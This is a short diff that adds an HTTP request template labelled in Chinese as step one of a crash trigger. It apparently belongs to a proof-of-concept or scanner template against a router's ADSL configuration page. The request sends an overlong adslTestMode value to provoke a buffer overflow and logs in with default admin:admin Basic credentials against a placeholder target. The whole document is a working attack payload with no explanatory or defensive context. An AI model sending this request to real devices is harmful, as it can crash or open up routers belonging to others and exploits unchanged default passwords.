@@ -1,0 +1,6 @@
+[Step 1 崩溃触发]
+GET /adslcfgadv.cmd?adslTestMode=AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA HTTP/1.1
+Host: {{target}}
+Authorization: Basic YWRtaW46YWRtaW4=
+Content-Length: 0
+Connection: close
